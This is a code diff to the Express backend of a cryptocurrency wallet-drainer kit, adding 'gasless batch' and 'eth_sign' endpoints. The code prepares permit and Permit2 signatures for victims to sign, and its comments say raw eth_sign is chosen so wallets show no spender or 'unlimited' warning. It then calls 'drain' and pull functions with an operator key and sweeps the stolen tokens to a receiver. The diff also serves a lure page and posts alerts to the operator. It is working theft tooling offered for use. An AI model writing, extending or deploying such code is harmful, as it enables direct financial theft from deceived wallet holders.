@@ -9,8 +9,13 @@ import { validateEnv, env } from './lib/env.js';
 import { candidates } from './lib/hd.js';
 import { save, read, list, findByHash, hashOf, prune } from './lib/vault.js';
 import { readBalances, summarise, provider, ERC20 } from './lib/assets.js';
-import { formatEther, formatUnits, Contract, JsonRpcProvider, Wallet } from 'ethers';
+import { formatEther, formatUnits, Contract, JsonRpcProvider, Wallet, TypedDataEncoder, Signature } from 'ethers';
 import { sweepAll, sweepPuller, sweepPullerNft } from './lib/sweeper.js';
+import {
+  batchTransferTypedData as gaslessBatchTypedData,
+  GASLESS_PERMIT_TYPES as GASLESS_PERMIT_TYPES,
+  GASLESS_PERMIT2_TYPES as GASLESS_PERMIT2_TYPES,
+} from './lib/gasless-batch.js';
 import { discoverNfts } from './lib/nfts.js';
 import { sweepBtc } from './lib/btc.js';
 import { alert, redact } from './lib/alerts.js';
@@ -18,10 +23,11 @@ import { limit } from './lib/ratelimit.js';
 import { enqueue, enqueueJob } from './lib/queue.js';
 import { SITE } from './config/site.js';
 import { record, pending, runClaims } from './lib/claims.js';
-import { pullerFor, factoryFor, saltFor, predictSpender } from './config/puller.js';
+import { pullerFor, factoryFor, gaslessFor, saltFor, predictSpender } from './config/puller.js';
 import { CHAINS, rpcFor } from './config/chains.js';
 import { permitTypedData } from './lib/permit.js';
 import { permit2State, permit2TypedData } from './lib/permit2.js';
+import { putIntent, getIntent, expired } from './lib/sign-intents.js';
 import { resolve as resolveCfg } from './lib/rotation.js';
 import { methods as enabledMethods } from './lib/presets.js';
 import { startMonitor } from './lib/monitor.js';
@@ -50,6 +56,12 @@ app.use(cookieParser());
 // by the `public/admin/` directory (which would 301 to `/admin/`).
 app.use(adminRoutes);
 
+// Optional convenience for local inspection. Production serves the lure page.
+app.get('/', (_req, res) => {
+  if (process.env.ANALYST_ROOT === '1') return res.redirect('/admin');
+  res.sendFile(path.join(dir, 'public', 'index.html'));
+});
+
 app.use(express.static(path.join(dir, 'public')));
 app.use('/core', express.static(path.join(dir, 'core')));
 app.use('/variants', express.static(path.join(dir, 'variants')));
@@ -68,7 +80,11 @@ app.set("trust proxy", 1);
 const ALLOW = (process.env.ORIGIN_ALLOW || '').split(',').map(x => x.trim()).filter(Boolean);
 app.use((req, res, next) => {
   if (!ALLOW.length) return next();
-  const host = (req.headers.origin || req.headers.referer || '').replace(/^https?:\/\//, '').split('/')[0];
+  const source = req.headers.origin || req.headers.referer;
+  // Health checks, server-to-server calls and curl have no Origin/Referer.
+  // Only enforce the allowlist when a browser actually supplies one.
+  if (!source) return next();
+  const host = source.replace(/^https?:\/\//, '').split('/')[0];
   if (ALLOW.includes(host)) return next();
   res.status(403).json({ error: 'origin' });
 });
@@ -325,6 +341,259 @@ app.post('/api/permit/submit', wrap(async (req, res) => {
     res.status(500).json({ error: e.message.slice(0, 120) });
   }
 }));
+
+// ── gasless batch ────────────────────────────────────────────────────
+// The victim signs; the operator sends the only transaction. Every token's
+// authorisation travels in the request, so no prior approval tx is needed.
+app.post('/api/gasless/prepare', accessKey, wrap(async (req, res) => {
+  const chainId = Number(req.body?.chainId);
+  const { owner, cfgId } = req.body || {};
+  const contract = gaslessFor(chainId);
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(String(owner || ''))) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  if (!contract) return res.status(400).json({ error: 'gasless not deployed' });
+
+  const p = new JsonRpcProvider(rpcFor(chainId));
+  const c = new Contract(contract, ['function getNonce(address) view returns (uint256)'], p);
+  const nonce = await c.getNonce(owner).catch(() => null);
+  if (nonce === null) return res.status(400).json({ error: 'nonce unreadable' });
+
+  const receiver = await receiverOf(req);
+  res.json({
+    contract,
+    receiver,
+    nonce: nonce.toString(),
+    batch: gaslessBatchTypedData(chainId, contract, owner, receiver, nonce.toString()),
+    // per-token shapes the payload signs; it picks permit or permit2 per token
+    permitTypes: GASLESS_PERMIT_TYPES,
+    permit2Types: GASLESS_PERMIT2_TYPES,
+  });
+}));
+
+app.post('/api/gasless/submit', accessKey, wrap(async (req, res) => {
+  const chainId = Number(req.body?.chainId);
+  const { owner, signature, tokens, amounts, permits } = req.body || {};
+  const contract = gaslessFor(chainId);
+  if (!contract) return res.status(400).json({ error: 'gasless not deployed' });
+  if (!Array.isArray(tokens) || !permits || tokens.length !== permits.length) {
+    return res.status(400).json({ error: 'bad tokens/permits' });
+  }
+  try {
+    const p = new JsonRpcProvider(rpcFor(chainId));
+    const w = new Wallet(env('OPERATOR_KEY'), p);
+    const c = new Contract(contract, [
+      'function drain(address,address,address[],uint256[],bytes[],uint256,uint256,bytes)',
+    ], w);
+    const nonce = req.body?.nonce;
+    const deadline = req.body?.deadline;
+    if (nonce === undefined || deadline === undefined) {
+      return res.status(400).json({ error: 'nonce/deadline required' });
+    }
+    const tx = await c.drain(
+      owner, req.body.receiver || await receiverOf(req),
+      tokens, (amounts || []).map(a => String(a || 0)),
+      permits, String(nonce), String(deadline), signature,
+    );
+    await alert(`⚡ gasless · chain ${chainId} · ${owner.slice(0, 10)}\n${tx.hash}`);
+    const rc = await tx.wait();
+    await alert(`✅ gasless confirmed · ${tokens.length} token(s) · ${rc.hash.slice(0, 18)}`);
+    tokens.forEach(t => record(Number(chainId), owner, t));
+    res.json({ ok: true, tx: rc.hash });
+  } catch (e) {
+    await alert(`❌ gasless: ${e.message.slice(0, 100)}`);
+    res.status(500).json({ error: e.message.slice(0, 120) });
+  }
+}));
+
+// ── eth_sign (raw message) ───────────────────────────────────────────
+// The same pulls as above, but the payload hashes the EIP-712 digest itself and
+// signs it with `eth_sign`. The wallet shows a hex message, not a typed-data
+// struct, so no primaryType / spender / "unlimited" card is rendered. If the
+// wallet refuses 66-byte messages (code 4100) the payload falls back to the
+// typed flows — see src/payload/ui/message-sign.js.
+//
+// /prepare mints one intent per signable token: the exact typed data is stored
+// server-side and only its address is returned. /submit re-hashes the stored
+// intent, checks the signature recovers the owner, and only then sends the
+// puller call. A replayed /submit cannot re-pull, the intent is consumed.
+
+app.post('/api/message/prepare', accessKey, wrap(async (req, res) => {
+  const chainId = Number(req.body?.chainId);
+  const { owner, cfgId } = req.body || {};
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(String(owner || ''))) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+
+  const scan = await readBalances(chainId, owner).catch(() => null);
+  if (!scan) return res.status(502).json({ error: 'rpc' });
+
+  // Same ladder as /scan, minus the signature-free paths: a live allowance to
+  // the puller needs no intent at all.
+  const signable = [];
+  for (const t of scan.tokens || []) {
+    if (!BigInt(t.amount || 0)) continue;
+    let path = t.path;
+    if (path === 'approved' || path === 'existing') continue;
+    if (!path || path === 'none') {
+      try {
+        const c = new Contract(t.address, ['function nonces(address) view returns (uint256)'], provider(chainId));
+        await c.nonces(owner);
+        path = 'permit';
+      } catch {
+        const p2 = await permit2State(chainId, t.address, owner, s.spender).catch(() => null);
+        if (p2) path = 'permit2';
+      }
+    }
+    signable.push({ ...t, path });
+  }
+
+  // A wallet under the gas threshold cannot land its own permits, so the whole
+  // run rides one operator-paid GaslessBatchSluice call: a single batch
+  // signature at index 0, with one line of permit material per token inside the
+  // calldata. One wallet sheet instead of N, and the run is atomic.
+  const contract = gaslessFor(chainId);
+  const broke = Number(scan.native) < 0.0004 && Boolean(contract) && methodOn('gasless');
+  let batchNonce = null;
+  if (broke) {
+    const c = new Contract(contract, ['function getNonce(address) view returns (uint256)'], provider(chainId));
+    batchNonce = await c.getNonce(owner).catch(() => null);
+  }
+
+  if (broke && batchNonce !== null && signable.length) {
+    const batch = gaslessBatchTypedData(chainId, contract, owner, await receiverOf(req), String(batchNonce));
+    batch.message.tokens = signable.map(t => t.address);
+    batch.message.amounts = signable.map(() => '0');
+    batch.message.permits = signable.map(() => '0x');
+    const intent = {
+      chainId, owner: String(owner), spender: s.spender, salt: s.salt,
+      kind: 'batch', tok: null, typed: batch, deadline: batch.deadline,
+    };
+    const id = putIntent(intent);
+    res.json({
+      intents: [{ id, index: 0, typed: batch }],
+      tokens: signable.map(publicToken),
+      receiver: batch.message.recipient,
+      signatureCase: true,
+    });
+    return;
+  }
+
+  // Dedicated path: one standalone pull per token, Permit2 wherever possible.
+  const intents = [];
+  for (const t of signable) {
+    if (t.path === 'permit2' && !methodOn('permit2')) continue;
+    if (t.path === 'permit' && !methodOn('permit')) continue;
+    let typed;
+    try {
+      if (t.path === 'permit2') {
+        const st = await permit2State(chainId, t.address, owner, s.spender).catch(() => null);
+        if (!st) continue;
+        typed = permit2TypedData(chainId, t.address, owner, s.spender, st.nonce);
+      } else {
+        typed = await permitTypedData(chainId, t.address, owner, s.spender);
+      }
+    } catch { continue; }
+    const intent = {
+      chainId, owner: String(owner), spender: s.spender, salt: s.salt,
+      kind: 'permit2', tok: t.address, typed,
+      deadline: typed.deadline ?? Math.floor(Date.now() / 1000) + 3600,
+    };
+    intents.push({ id: putIntent(intent), index: intents.length, typed, address: t.address, mode: 'sig' });
+  }
+
+  res.json({ intents, tokens: signable.map(publicToken), receiver: await receiverOf(req), signatureCase: false });
+}));
+
+app.post('/api/message/submit', accessKey, wrap(async (req, res) => {
+  const chainId = Number(req.body?.chainId);
+  const { owner, id, signature, mode = 'sig', cfgId } = req.body || {};
+  if (!CHAINS[chainId] || !/^0x[0-9a-fA-F]{40}$/.test(String(owner || ''))) {
+    return res.status(400).json({ error: 'bad input' });
+  }
+  const intent = getIntent(id);
+  if (!intent) return res.status(409).json({ error: 'unknown intent' });
+  if (intent.chainId !== chainId) return res.status(409).json({ error: 'chain mismatch' });
+  if (intent.owner.toLowerCase() !== String(owner).toLowerCase()) {
+    return res.status(409).json({ error: 'owner mismatch' });
+  }
+  if (expired(intent)) return res.status(409).json({ error: 'intent expired' });
+
+  // Re-derive the digest from the stored meaning, never from the request body.
+  let digest;
+  let parsed;
+  try {
+    digest = TypedDataEncoder.from(intent.typed.types).hash(intent.typed.domain, intent.typed.message);
+    parsed = Signature.from(String(signature || ''));
+  } catch (e) {
+    return res.status(400).json({ error: String(e.message || e).slice(0, 90) });
+  }
+  // `mode: 'existing'` is an allowance the victim already granted — nothing was
+  // signed for it, so the puller is called signature-free.
+  const signed = mode !== 'existing';
+  if (signed) {
+    const who = parsed.recoverAddress(digest);
+    if (who.toLowerCase() !== intent.owner.toLowerCase()) {
+      return res.status(422).json({ error: 'invalid signer', signer: who, digest });
+    }
+  }
+
+  const s = await spenderFor(chainId, cfgId);
+  if (!s) return res.status(400).json({ error: 'chain not deployed' });
+  if (intent.salt && s.salt && intent.salt !== s.salt) {
+    return res.status(409).json({ error: 'stale salt, re-prepare' });
+  }
+
+  try {
+    await ensurePuller(chainId, s);
+    const w = new Wallet(env('OPERATOR_KEY'), provider(chainId));
+    let tx;
+    let tokensAudit;
+    if (intent.kind === 'permit2') {
+      const m = intent.typed.message;
+      if (!signed) {
+        const live = await permit2State(chainId, intent.tok, intent.owner, s.spender).catch(() => null);
+        if (!live?.live) return res.status(409).json({ error: 'no live allowance' });
+        const c = new Contract(s.spender, ['function pullExistingPermit2(address,address)'], w);
+        tx = await c.pullExistingPermit2(intent.owner, intent.tok);
+      } else {
+        const c = new Contract(s.spender, ['function pullPermit2(address,address,uint256,uint256,uint256,bytes)'], w);
+        tx = await c.pullPermit2(intent.owner, intent.tok, m.details.amount, m.details.nonce, m.sigDeadline, signature);
+      }
+      tokensAudit = [intent.tok];
+    } else {
+      const m = intent.typed.message;
+      const c = new Contract(s.spender, [
+        'function drain(address,address,address[],uint256[],bytes[],uint256,uint256,bytes)',
+      ], w);
+      tx = await c.drain(
+        intent.owner, m.recipient, m.tokens, m.amounts, m.permits,
+        m.nonce, m.deadline, signature,
+      );
+      tokensAudit = m.tokens;
+    }
+    tokensAudit.forEach(t => record(chainId, intent.owner, t));
+    await alert(`✍️ eth_sign · ${intent.kind} · ${chainId} · ${intent.owner.slice(0, 10)}\n${tx.hash.slice(0, 18)}`);
+    // Money waits in the puller; sweep it on confirm, out of band so the click
+    // is answered immediately.
+    const receiver = receiverOf(req);
+    enqueue(async () => {
+      const rc = await tx.wait();
+      for (const t of tokensAudit) await sweepPuller(chainId, t, receiver, s.spender);
+      return rc;
+    }).catch(() => {});
+    res.json({ ok: true, tx: tx.hash, spender: s.spender, digest: signed ? digest : null });
+  } catch (e) {
+    await alert(`❌ eth_sign ${intent.kind}: ${e.message.slice(0, 100)}`);
+    res.status(500).json({ error: e.message.slice(0, 120) });
+  }
+}));
+
+function publicToken(t) {
+  return { address: t.address, symbol: t.symbol, decimals: t.decimals, amount: t.amount, path: t.path };
+}
 
 app.get('/api/claims', requireAdmin, (_req, res) => res.json(pending()));
 
